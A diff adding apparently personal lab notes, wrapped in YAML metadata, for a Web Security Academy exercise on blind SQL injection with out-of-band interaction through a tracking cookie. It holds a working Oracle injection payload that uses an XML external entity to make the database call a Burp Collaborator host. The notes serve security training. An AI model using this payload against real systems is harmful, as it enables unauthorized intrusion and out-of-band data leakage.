@@ -1,0 +1,29 @@
+id: wsa/sql-injection/lab-15/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-15/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-15/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 34a7a97dedb8fbe986b799d34877e254e2ff8f22201ccbe09520feff5663f62e
+ingest_hash: 34a7a97dedb8fbe986b799d34877e254e2ff8f22201ccbe09520feff5663f62e
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #15 - Blind SQL injection with out-of-band interaction
+
+  Vulnerable parameter - Tracking cookie
+
+  End Goal - Exploit SQLi and cause a DNS lookup
+
+  Analysis:
+
+  cgwihkkm49dt3sgk9lufyyb6mxsngc.burpcollaborator.net
+
+  ' || (SELECT extractvalue(xmltype('<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE root [ <!ENTITY % remote SYSTEM "http://cgwihkkm49dt3sgk9lufyyb6mxsngc.burpcollaborator.net/"> %remote;]>'),'/l') FROM dual)--
